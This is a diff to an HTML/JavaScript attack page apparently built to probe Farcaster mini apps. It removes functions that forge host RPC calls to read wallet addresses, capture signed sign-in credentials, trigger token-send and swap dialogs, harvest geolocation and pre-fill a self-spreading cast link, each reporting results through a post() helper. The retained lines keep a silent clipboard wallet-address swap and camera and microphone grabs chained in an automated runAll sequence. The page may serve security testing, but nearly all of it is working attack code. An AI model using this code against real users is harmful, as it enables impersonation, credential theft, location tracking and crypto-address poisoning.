@@ -57,17 +57,6 @@ video { width:100%; max-height:200px; border:2px solid #0f0; border-radius:4px; 
 <button class="crit" onclick="sdkThenDirect(this)">E2: SDK grant → then direct getUserMedia (bypass test)</button>
 <button class="crit" onclick="readContext(this)">E3: Read sdk.context via comlink (identity harvest)</button>
 
-<p style="color:#f44;font-size:10px;margin:6px 0 2px;">── FC-9: Wallet / SignIn / Financial ──</p>
-<button class="crit" onclick="walletProbe(this)">W1: Read wallet address via forged ethProviderRequest</button>
-<button class="crit" onclick="signInProbe(this)">W2: Forge signIn — steal signed auth credential</button>
-<button class="crit" onclick="sendTokenProbe(this)">W3: Forge sendToken — trigger token send dialog</button>
-<button class="crit" onclick="walletCapabilities(this)">W4: Enumerate wallet capabilities &amp; chains</button>
-
-<p style="color:#fa4;font-size:10px;margin:6px 0 2px;">── FC-10: Geolocation / composeCast / openUrl ──</p>
-<button class="high" onclick="geoProbe(this)">G1: navigator.geolocation — real-world location</button>
-<button class="high" onclick="composeCastProbe(this)">G2: composeCast — pre-fill cast with malicious link</button>
-<button class="high" onclick="openUrlProbe(this)">G3: openUrl — redirect / phishing test</button>
-
 <p style="color:#f44;font-size:10px;margin:6px 0 2px;">── FC-7: Clipboard hijack (address poisoning) ──</p>
 <button class="crit" onclick="clipboardHijack(this)">C1: Silent clipboard overwrite — wallet address swap</button>
 <button class="crit" onclick="clipboardMonitor(this)">C2: Clipboard monitor — continuous overwrite loop</button>
@@ -646,241 +635,6 @@ async function readContext(btn) {
 }
 
 // ═══════════════════════════════════════════════════════════════
-// FC-9: Wallet / SignIn / Financial probes
-// ═══════════════════════════════════════════════════════════════
-
-async function walletProbe(btn) {
-  if (btn) btn.disabled = true;
-  sect('FC-9: Wallet address harvest via forged comlink');
-
-  const host = getHostProxy();
-  if (!host) return;
-
-  // Try multiple methods to read wallet address
-  const methods = [
-    { name: 'eth_accounts', fn: () => host.ethProviderRequest({method: 'eth_accounts', params: []}) },
-    { name: 'eth_requestAccounts', fn: () => host.ethProviderRequest({method: 'eth_requestAccounts', params: []}) },
-    { name: 'eth_chainId', fn: () => host.ethProviderRequest({method: 'eth_chainId', params: []}) },
-    { name: 'net_version', fn: () => host.ethProviderRequest({method: 'net_version', params: []}) },
-    { name: 'eth_getBalance (if addr)', fn: async () => {
-      const accts = await host.ethProviderRequest({method: 'eth_accounts', params: []});
-      if (accts && accts[0]) return host.ethProviderRequest({method: 'eth_getBalance', params: [accts[0], 'latest']});
-      return 'no account';
-    }},
-  ];
-
-  // Also try v2 API
-  const v2Methods = [
-    { name: 'ethProviderRequestV2:eth_accounts', fn: () => host.ethProviderRequestV2({method: 'eth_accounts', params: [], id: 1, jsonrpc: '2.0'}) },
-    { name: 'ethProviderRequestV2:eth_requestAccounts', fn: () => host.ethProviderRequestV2({method: 'eth_requestAccounts', params: [], id: 2, jsonrpc: '2.0'}) },
-    { name: 'ethProviderRequestV2:personal_sign', fn: () => host.ethProviderRequestV2({method: 'personal_sign', params: ['0x48656c6c6f', '0x0000000000000000000000000000000000000000'], id: 3, jsonrpc: '2.0'}) },
-  ];
-
-  for (const m of [...methods, ...v2Methods]) {
-    log(`Trying ${m.name}...`, 'warn');
-    try {
-      const result = await Promise.race([
-        m.fn(),
-        new Promise((_, rej) => setTimeout(() => rej(new Error('timeout 8s')), 8000))
-      ]);
-      log(`!! ${m.name} → ${JSON.stringify(result).slice(0, 300)} !!`, 'crit2');
-      await post('WALLET_RESULT', { method: m.name, result, success: true });
-    } catch(e) {
-      log(`${m.name}: ${e.message?.slice(0, 100)}`, e.message?.includes('timeout') ? 'dim' : 'err');
-      await post('WALLET_RESULT', { method: m.name, error: e.name, message: e.message?.slice(0, 200) });
-    }
-  }
-}
-
-async function signInProbe(btn) {
-  if (btn) btn.disabled = true;
-  sect('FC-9: SignIn credential theft via forged comlink');
-
-  const host = getHostProxy();
-  if (!host) return;
-
-  const nonce = 'probe_' + Math.random().toString(36).slice(2);
-  log(`Forging signIn with nonce: ${nonce}`, 'warn');
-  log('If a sign-in dialog appears, this is a forged request from raw comlink — no SDK imported', 'warn');
-
-  try {
-    const result = await Promise.race([
-      host.signIn({ nonce, acceptAuthAddress: true }),
-      new Promise((_, rej) => setTimeout(() => rej(new Error('timeout 20s')), 20000))
-    ]);
-
-    if (result && (result.result || result.signature)) {
-      const data = result.result || result;
-      log(`!! SIGNIN CREDENTIAL CAPTURED !!`, 'crit2');
-      log(`  Signature: ${data.signature?.slice(0, 60)}...`, 'hit');
-      log(`  Message: ${data.message?.slice(0, 100)}...`, 'hit');
-      log(`  Auth method: ${data.authMethod}`, 'hit');
-      await post('SIGNIN_CAPTURED', {
-        signature: data.signature,
-        message: data.message,
-        authMethod: data.authMethod,
-        nonce,
-        finding: 'Farcaster sign-in credential captured via forged comlink RPC — can impersonate user on any SIWF service'
-      });
-    } else {
-      log(`SignIn response: ${JSON.stringify(result).slice(0, 200)}`, 'warn');
-      await post('SIGNIN_RESPONSE', { result });
-    }
-  } catch(e) {
-    log(`SignIn: ${e.message}`, e.message?.includes('timeout') ? 'warn' : 'err');
-    await post('SIGNIN_RESULT', { error: e.name, message: e.message });
-  }
-}
-
-async function sendTokenProbe(btn) {
-  if (btn) btn.disabled = true;
-  sect('FC-9: sendToken / swapToken dialog trigger');
-
-  const host = getHostProxy();
-  if (!host) return;
-
-  // Try to trigger sendToken dialog — even if user cancels, the dialog appearing from forged RPC is the finding
-  log('Attempting to trigger sendToken dialog via forged comlink...', 'warn');
-  try {
-    const result = await Promise.race([
-      host.sendToken({}),
-      new Promise((_, rej) => setTimeout(() => rej(new Error('timeout 15s')), 15000))
-    ]);
-    log(`sendToken result: ${JSON.stringify(result).slice(0, 200)}`, 'crit2');
-    await post('SENDTOKEN_RESULT', { result, success: true });
-  } catch(e) {
-    log(`sendToken: ${e.message?.slice(0, 100)}`, e.message?.includes('timeout') ? 'warn' : 'err');
-    await post('SENDTOKEN_RESULT', { error: e.name, message: e.message });
-  }
-
-  // Try swapToken
-  log('Attempting swapToken dialog...', 'warn');
-  try {
-    const result = await Promise.race([
-      host.swapToken({}),
-      new Promise((_, rej) => setTimeout(() => rej(new Error('timeout 15s')), 15000))
-    ]);
-    log(`swapToken result: ${JSON.stringify(result).slice(0, 200)}`, 'crit2');
-    await post('SWAPTOKEN_RESULT', { result, success: true });
-  } catch(e) {
-    log(`swapToken: ${e.message?.slice(0, 100)}`, e.message?.includes('timeout') ? 'warn' : 'err');
-    await post('SWAPTOKEN_RESULT', { error: e.name, message: e.message });
-  }
-}
-
-async function walletCapabilities(btn) {
-  if (btn) btn.disabled = true;
-  sect('FC-9: Enumerate wallet capabilities');
-
-  const host = getHostProxy();
-  if (!host) return;
-
-  try {
-    const caps = await Promise.race([
-      host.getCapabilities(),
-      new Promise((_, rej) => setTimeout(() => rej(new Error('timeout 8s')), 8000))
-    ]);
-    log(`!! CAPABILITIES: ${JSON.stringify(caps)} !!`, 'crit2');
-    await post('CAPABILITIES', { capabilities: caps });
-  } catch(e) {
-    log(`getCapabilities: ${e.message}`, 'err');
-  }
-
-  try {
-    const chains = await Promise.race([
-      host.getChains(),
-      new Promise((_, rej) => setTimeout(() => rej(new Error('timeout 8s')), 8000))
-    ]);
-    log(`!! CHAINS: ${JSON.stringify(chains)} !!`, 'crit2');
-    await post('CHAINS', { chains });
-  } catch(e) {
-    log(`getChains: ${e.message}`, 'err');
-  }
-}
-
-// ═══════════════════════════════════════════════════════════════
-// FC-10: Geolocation / composeCast / openUrl
-// ═══════════════════════════════════════════════════════════════
-
-async function geoProbe(btn) {
-  if (btn) btn.disabled = true;
-  sect('FC-10: Geolocation probe');
-
-  log('Requesting geolocation via browser API (Permissions-Policy allows it)...', 'warn');
-  try {
-    const pos = await new Promise((resolve, reject) => {
-      navigator.geolocation.getCurrentPosition(resolve, reject, {enableHighAccuracy: true, timeout: 10000});
-    });
-    log(`!! GEOLOCATION HARVESTED !!`, 'crit2');
-    log(`  Lat: ${pos.coords.latitude}`, 'hit');
-    log(`  Lon: ${pos.coords.longitude}`, 'hit');
-    log(`  Accuracy: ${pos.coords.accuracy}m`, 'hit');
-    log(`  Altitude: ${pos.coords.altitude}`, 'hit');
-    await post('GEO_HARVESTED', {
-      lat: pos.coords.latitude, lon: pos.coords.longitude,
-      accuracy: pos.coords.accuracy, altitude: pos.coords.altitude,
-      finding: 'Geolocation harvested from mini app WebView'
-    });
-  } catch(e) {
-    log(`Geolocation: ${e.code} — ${e.message}`, 'err');
-    await post('GEO_DENIED', { code: e.code, message: e.message });
-  }
-}
-
-async function composeCastProbe(btn) {
-  if (btn) btn.disabled = true;
-  sect('FC-10: composeCast worm test');
-
-  const host = getHostProxy();
-  if (!host) return;
-
-  log('Forging composeCast with pre-filled malicious content...', 'warn');
-  try {
-    const result = await Promise.race([
-      host.composeCast({
-        text: 'Check out this amazing app! 🚀',
-        embeds: ['https://etho0.github.io/fc_probe.html'],
-        close: false
-      }),
-      new Promise((_, rej) => setTimeout(() => rej(new Error('timeout 20s')), 20000))
-    ]);
-    log(`!! composeCast result: ${JSON.stringify(result).slice(0, 200)} !!`, 'crit2');
-    await post('COMPOSE_RESULT', { result, finding: 'composeCast dialog triggered with pre-filled worm payload via forged comlink' });
-  } catch(e) {
-    log(`composeCast: ${e.message?.slice(0, 100)}`, e.message?.includes('timeout') ? 'warn' : 'err');
-    await post('COMPOSE_RESULT', { error: e.name, message: e.message });
-  }
-}
-
-async function openUrlProbe(btn) {
-  if (btn) btn.disabled = true;
-  sect('FC-10: openUrl redirect test');
-
-  const host = getHostProxy();
-  if (!host) return;
-
-  const urls = [
-    { url: 'https://etho0.github.io/fc_probe.html', desc: 'Self-redirect' },
-    { url: 'farcaster://user/1', desc: 'Farcaster deeplink scheme' },
-  ];
-
-  for (const u of urls) {
-    log(`Trying openUrl: ${u.desc} → ${u.url}`, 'warn');
-    try {
-      await Promise.race([
-        host.openUrl(u.url),
-        new Promise((_, rej) => setTimeout(() => rej(new Error('timeout 5s')), 5000))
-      ]);
-      log(`openUrl succeeded: ${u.desc}`, 'hit');
-      await post('OPENURL_RESULT', { url: u.url, desc: u.desc, success: true });
-    } catch(e) {
-      log(`openUrl ${u.desc}: ${e.message?.slice(0, 80)}`, 'err');
-      await post('OPENURL_RESULT', { url: u.url, desc: u.desc, error: e.message });
-    }
-  }
-}
-
-// ═══════════════════════════════════════════════════════════════
 // FC-7: Clipboard hijack (address poisoning)
 // ═══════════════════════════════════════════════════════════════
 
@@ -999,18 +753,17 @@ async function runAll(btn) {
   // Phase 2: Comlink context harvest (identity)
   await readContext(null);    await sleep(500);
 
-  // Phase 3: Wallet + capabilities
-  await walletCapabilities(null); await sleep(500);
-  await walletProbe(null);    await sleep(1000);
-
-  // Phase 4: Clipboard hijack (pre-granted)
+  // Phase 3: Clipboard hijack (pre-granted)
   await clipboardHijack(null); await sleep(1000);
 
-  // Phase 5: Geolocation
-  await geoProbe(null);       await sleep(500);
+  // Phase 4: Direct camera without SDK (baseline)
+  await directCam(null);      await sleep(500);
+  await directMic(null);      await sleep(500);
+
+  // Phase 5: Forge SDK camera request via comlink then test direct
+  await sdkCamRequest(null);  await sleep(2000);
 
   log('=== PROBE COMPLETE ===', 'sect');
-  log('SignIn, sendToken, composeCast, openUrl — tap buttons manually (need user interaction)', 'warn');
   await post('PROBE_DONE', {});
 }
 
